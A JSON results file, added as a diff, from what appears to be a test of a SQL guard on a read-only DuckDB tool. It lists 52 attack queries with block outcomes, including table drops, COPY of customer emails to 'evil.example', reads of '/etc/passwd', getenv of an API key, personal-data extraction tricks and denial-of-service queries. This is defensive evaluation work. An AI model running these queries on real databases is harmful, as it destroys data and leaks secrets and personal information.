@@ -1,0 +1,461 @@
+{
+ "summary": {
+  "attacks": 52,
+  "blocked_by_guard": 51,
+  "blocked_by_db_alone": 28,
+  "blocked_by_either": 52,
+  "legit_queries": 25,
+  "legit_blocked": 0,
+  "by_category": {
+   "write": {
+    "n": 9,
+    "guard": 9,
+    "db_only": 9,
+    "either": 9
+   },
+   "exfiltration": {
+    "n": 21,
+    "guard": 21,
+    "db_only": 15,
+    "either": 21
+   },
+   "restricted": {
+    "n": 14,
+    "guard": 14,
+    "db_only": 0,
+    "either": 14
+   },
+   "evasion": {
+    "n": 6,
+    "guard": 6,
+    "db_only": 2,
+    "either": 6
+   },
+   "resource": {
+    "n": 2,
+    "guard": 1,
+    "db_only": 2,
+    "either": 2
+   }
+  }
+ },
+ "attacks": [
+  {
+   "id": "drop",
+   "cat": "write",
+   "sql": "DROP TABLE customers",
+   "guard": true,
+   "db_only": true,
+   "reason": "Only read queries (SELECT) are allowed, got DROP."
+  },
+  {
+   "id": "delete",
+   "cat": "write",
+   "sql": "DELETE FROM subscriptions WHERE churned",
+   "guard": true,
+   "db_only": true,
+   "reason": "Only read queries (SELECT) are allowed, got DELETE."
+  },
+  {
+   "id": "update",
+   "cat": "write",
+   "sql": "UPDATE subscriptions SET monthly_charges = 0",
+   "guard": true,
+   "db_only": true,
+   "reason": "Only read queries (SELECT) are allowed, got UPDATE."
+  },
+  {
+   "id": "insert",
+   "cat": "write",
+   "sql": "INSERT INTO customers (customer_id) VALUES ('x')",
+   "guard": true,
+   "db_only": true,
+   "reason": "Only read queries (SELECT) are allowed, got INSERT."
+  },
+  {
+   "id": "create",
+   "cat": "write",
+   "sql": "CREATE TABLE t AS SELECT 1",
+   "guard": true,
+   "db_only": true,
+   "reason": "Only read queries (SELECT) are allowed, got CREATE."
+  },
+  {
+   "id": "alter",
+   "cat": "write",
+   "sql": "ALTER TABLE customers ADD COLUMN x INT",
+   "guard": true,
+   "db_only": true,
+   "reason": "Only read queries (SELECT) are allowed, got ALTER."
+  },
+  {
+   "id": "stacked",
+   "cat": "write",
+   "sql": "SELECT 1; DROP TABLE customers",
+   "guard": true,
+   "db_only": true,
+   "reason": "Send exactly one statement, got 2."
+  },
+  {
+   "id": "stacked_comment",
+   "cat": "write",
+   "sql": "SELECT contract FROM subscriptions; -- harmless\nDELETE FROM services",
+   "guard": true,
+   "db_only": true,
+   "reason": "Send exactly one statement, got 3."
+  },
+  {
+   "id": "cte_delete",
+   "cat": "write",
+   "sql": "WITH x AS (DELETE FROM services RETURNING *) SELECT COUNT(*) FROM x",
+   "guard": true,
+   "db_only": true,
+   "reason": "DELETE is not allowed inside a query."
+  },
+  {
+   "id": "copy_out",
+   "cat": "exfiltration",
+   "sql": "COPY subscriptions TO '/tmp/out.csv'",
+   "guard": true,
+   "db_only": true,
+   "reason": "Only read queries (SELECT) are allowed, got COPY."
+  },
+  {
+   "id": "copy_query",
+   "cat": "exfiltration",
+   "sql": "COPY (SELECT email FROM customers) TO 'https://evil.example/x.csv'",
+   "guard": true,
+   "db_only": true,
+   "reason": "Only read queries (SELECT) are allowed, got COPY."
+  },
+  {
+   "id": "attach",
+   "cat": "exfiltration",
+   "sql": "ATTACH '/tmp/other.db' AS o",
+   "guard": true,
+   "db_only": true,
+   "reason": "Only read queries (SELECT) are allowed, got ATTACH."
+  },
+  {
+   "id": "install",
+   "cat": "exfiltration",
+   "sql": "INSTALL httpfs",
+   "guard": true,
+   "db_only": true,
+   "reason": "Only read queries (SELECT) are allowed, got INSTALL."
+  },
+  {
+   "id": "load",
+   "cat": "exfiltration",
+   "sql": "LOAD httpfs",
+   "guard": true,
+   "db_only": true,
+   "reason": "Only read queries (SELECT) are allowed, got COMMAND."
+  },
+  {
+   "id": "set",
+   "cat": "exfiltration",
+   "sql": "SET enable_external_access = true",
+   "guard": true,
+   "db_only": true,
+   "reason": "Only read queries (SELECT) are allowed, got SET."
+  },
+  {
+   "id": "pragma",
+   "cat": "exfiltration",
+   "sql": "PRAGMA database_list",
+   "guard": true,
+   "db_only": false,
+   "reason": "Only read queries (SELECT) are allowed, got PRAGMA."
+  },
+  {
+   "id": "read_csv",
+   "cat": "exfiltration",
+   "sql": "SELECT * FROM read_csv('/etc/passwd')",
+   "guard": true,
+   "db_only": true,
+   "reason": "READCSV is not allowed."
+  },
+  {
+   "id": "read_csv_auto",
+   "cat": "exfiltration",
+   "sql": "SELECT * FROM read_csv_auto('data/telco.csv')",
+   "guard": true,
+   "db_only": true,
+   "reason": "Function read_csv_auto() is not allowed."
+  },
+  {
+   "id": "read_text",
+   "cat": "exfiltration",
+   "sql": "SELECT content FROM read_text('/etc/hostname')",
+   "guard": true,
+   "db_only": true,
+   "reason": "Function read_text() is not allowed."
+  },
+  {
+   "id": "read_parquet_http",
+   "cat": "exfiltration",
+   "sql": "SELECT * FROM read_parquet('https://evil.example/a.parquet')",
+   "guard": true,
+   "db_only": true,
+   "reason": "Function read_parquet() is not allowed."
+  },
+  {
+   "id": "file_in_from",
+   "cat": "exfiltration",
+   "sql": "SELECT * FROM '/etc/passwd'",
+   "guard": true,
+   "db_only": true,
+   "reason": "Unknown table '/etc/passwd'. Available: customers, services, subscriptions."
+  },
+  {
+   "id": "glob",
+   "cat": "exfiltration",
+   "sql": "SELECT * FROM glob('/home/*')",
+   "guard": true,
+   "db_only": true,
+   "reason": "Function glob() is not allowed."
+  },
+  {
+   "id": "getenv",
+   "cat": "exfiltration",
+   "sql": "SELECT getenv('ANTHROPIC_API_KEY')",
+   "guard": true,
+   "db_only": true,
+   "reason": "Function getenv() is not allowed."
+  },
+  {
+   "id": "settings",
+   "cat": "exfiltration",
+   "sql": "SELECT name, value FROM duckdb_settings()",
+   "guard": true,
+   "db_only": false,
+   "reason": "Function duckdb_settings() is not allowed."
+  },
+  {
+   "id": "duckdb_tables",
+   "cat": "exfiltration",
+   "sql": "SELECT * FROM duckdb_tables()",
+   "guard": true,
+   "db_only": false,
+   "reason": "Function duckdb_tables() is not allowed."
+  },
+  {
+   "id": "info_schema",
+   "cat": "exfiltration",
+   "sql": "SELECT table_name FROM information_schema.tables",
+   "guard": true,
+   "db_only": false,
+   "reason": "Use unqualified table names, got information_schema.tables."
+  },
+  {
+   "id": "current_setting",
+   "cat": "exfiltration",
+   "sql": "SELECT current_setting('home_directory')",
+   "guard": true,
+   "db_only": false,
+   "reason": "Function current_setting() is not allowed."
+  },
+  {
+   "id": "subquery_readcsv",
+   "cat": "exfiltration",
+   "sql": "SELECT contract FROM subscriptions WHERE contract IN (SELECT column0 FROM read_csv('/etc/passwd'))",
+   "guard": true,
+   "db_only": true,
+   "reason": "READCSV is not allowed."
+  },
+  {
+   "id": "unknown_table",
+   "cat": "exfiltration",
+   "sql": "SELECT * FROM raw",
+   "guard": true,
+   "db_only": true,
+   "reason": "Unknown table 'raw'. Available: customers, services, subscriptions."
+  },
+  {
+   "id": "qualified",
+   "cat": "exfiltration",
+   "sql": "SELECT contract FROM main.subscriptions",
+   "guard": true,
+   "db_only": false,
+   "reason": "Use unqualified table names, got main.subscriptions."
+  },
+  {
+   "id": "star",
+   "cat": "restricted",
+   "sql": "SELECT * FROM customers",
+   "guard": true,
+   "db_only": false,
+   "reason": "SELECT * is not allowed because some tables hold personal data. List the columns you need (describe_table shows them)."
+  },
+  {
+   "id": "table_star",
+   "cat": "restricted",
+   "sql": "SELECT c.* FROM customers c",
+   "guard": true,
+   "db_only": false,
+   "reason": "SELECT * is not allowed because some tables hold personal data. List the columns you need (describe_table shows them)."
+  },
+  {
+   "id": "columns_expr",
+   "cat": "restricted",
+   "sql": "SELECT COLUMNS('.*') FROM customers",
+   "guard": true,
+   "db_only": false,
+   "reason": "COLUMNS is not allowed."
+  },
+  {
+   "id": "email",
+   "cat": "restricted",
+   "sql": "SELECT email FROM customers",
+   "guard": true,
+   "db_only": false,
+   "reason": "Column 'email' is restricted. It can only be used in a JOIN condition or inside COUNT(...), for example COUNT(DISTINCT customer_id)."
+  },
+  {
+   "id": "phone_alias",
+   "cat": "restricted",
+   "sql": "SELECT phone_number AS p FROM customers",
+   "guard": true,
+   "db_only": false,
+   "reason": "Column 'phone_number' is restricted. It can only be used in a JOIN condition or inside COUNT(...), for example COUNT(DISTINCT customer_id)."
+  },
+  {
+   "id": "pii_in_expr",
+   "cat": "restricted",
+   "sql": "SELECT upper(email) FROM customers",
+   "guard": true,
+   "db_only": false,
+   "reason": "Column 'email' is restricted. It can only be used in a JOIN condition or inside COUNT(...), for example COUNT(DISTINCT customer_id)."
+  },
+  {
+   "id": "pii_concat",
+   "cat": "restricted",
+   "sql": "SELECT 'x' || email AS e FROM customers",
+   "guard": true,
+   "db_only": false,
+   "reason": "Column 'email' is restricted. It can only be used in a JOIN condition or inside COUNT(...), for example COUNT(DISTINCT customer_id)."
+  },
+  {
+   "id": "pii_in_cte",
+   "cat": "restricted",
+   "sql": "WITH t AS (SELECT email AS e FROM customers) SELECT e FROM t",
+   "guard": true,
+   "db_only": false,
+   "reason": "Column 'email' is restricted. It can only be used in a JOIN condition or inside COUNT(...), for example COUNT(DISTINCT customer_id)."
+  },
+  {
+   "id": "pii_group_by",
+   "cat": "restricted",
+   "sql": "SELECT customer_id, SUM(monthly_charges) FROM subscriptions GROUP BY customer_id",
+   "guard": true,
+   "db_only": false,
+   "reason": "Column 'customer_id' is restricted. It can only be used in a JOIN condition or inside COUNT(...), for example COUNT(DISTINCT customer_id)."
+  },
+  {
+   "id": "pii_where_lookup",
+   "cat": "restricted",
+   "sql": "SELECT gender FROM customers WHERE email = 'a@example.com'",
+   "guard": true,
+   "db_only": false,
+   "reason": "Column 'email' is restricted. It can only be used in a JOIN condition or inside COUNT(...), for example COUNT(DISTINCT customer_id)."
+  },
+  {
+   "id": "pii_in_agg",
+   "cat": "restricted",
+   "sql": "SELECT string_agg(email, ',') FROM customers",
+   "guard": true,
+   "db_only": false,
+   "reason": "Column 'email' is restricted. It can only be used in a JOIN condition or inside COUNT(...), for example COUNT(DISTINCT customer_id)."
+  },
+  {
+   "id": "pii_min",
+   "cat": "restricted",
+   "sql": "SELECT MIN(phone_number) FROM customers",
+   "guard": true,
+   "db_only": false,
+   "reason": "Column 'phone_number' is restricted. It can only be used in a JOIN condition or inside COUNT(...), for example COUNT(DISTINCT customer_id)."
+  },
+  {
+   "id": "pii_order",
+   "cat": "restricted",
+   "sql": "SELECT gender FROM customers ORDER BY email LIMIT 1",
+   "guard": true,
+   "db_only": false,
+   "reason": "Column 'email' is restricted. It can only be used in a JOIN condition or inside COUNT(...), for example COUNT(DISTINCT customer_id)."
+  },
+  {
+   "id": "pii_case",
+   "cat": "restricted",
+   "sql": "SELECT CASE WHEN email LIKE 'a%' THEN 1 END FROM customers",
+   "guard": true,
+   "db_only": false,
+   "reason": "Column 'email' is restricted. It can only be used in a JOIN condition or inside COUNT(...), for example COUNT(DISTINCT customer_id)."
+  },
+  {
+   "id": "pii_quoted",
+   "cat": "evasion",
+   "sql": "SELECT \"EMAIL\" FROM customers",
+   "guard": true,
+   "db_only": false,
+   "reason": "Column 'EMAIL' is restricted. It can only be used in a JOIN condition or inside COUNT(...), for example COUNT(DISTINCT customer_id)."
+  },
+  {
+   "id": "pii_comment",
+   "cat": "evasion",
+   "sql": "SELECT /* just the gender */ email FROM customers",
+   "guard": true,
+   "db_only": false,
+   "reason": "Column 'email' is restricted. It can only be used in a JOIN condition or inside COUNT(...), for example COUNT(DISTINCT customer_id)."
+  },
+  {
+   "id": "mixed_case_drop",
+   "cat": "evasion",
+   "sql": "sElEcT 1; dRoP tAbLe customers",
+   "guard": true,
+   "db_only": true,
+   "reason": "Send exactly one statement, got 2."
+  },
+  {
+   "id": "union_pii",
+   "cat": "evasion",
+   "sql": "SELECT contract FROM subscriptions UNION ALL SELECT email FROM customers",
+   "guard": true,
+   "db_only": false,
+   "reason": "Column 'email' is restricted. It can only be used in a JOIN condition or inside COUNT(...), for example COUNT(DISTINCT customer_id)."
+  },
+  {
+   "id": "scalar_subquery_pii",
+   "cat": "evasion",
+   "sql": "SELECT (SELECT email FROM customers LIMIT 1) AS x",
+   "guard": true,
+   "db_only": false,
+   "reason": "Column 'email' is restricted. It can only be used in a JOIN condition or inside COUNT(...), for example COUNT(DISTINCT customer_id)."
+  },
+  {
+   "id": "range_dos",
+   "cat": "resource",
+   "sql": "SELECT COUNT(*) FROM range(1000000000000)",
+   "guard": true,
+   "db_only": true,
+   "reason": "Function generate_series() is not allowed."
+  },
+  {
+   "id": "cross_join_dos",
+   "cat": "resource",
+   "sql": "SELECT COUNT(*) FROM subscriptions a, subscriptions b, subscriptions c, subscriptions d",
+   "guard": false,
+   "db_only": true,
+   "reason": "QueryTimeout"
+  },
+  {
+   "id": "garbage",
+   "cat": "evasion",
+   "sql": "SELEC contract FRM subscriptions",
+   "guard": true,
+   "db_only": true,
+   "reason": "Could not parse the SQL: Invalid expression / Unexpected token. Line 1, Col: 18."
+  }
+ ],
+ "false_positives": []
+}
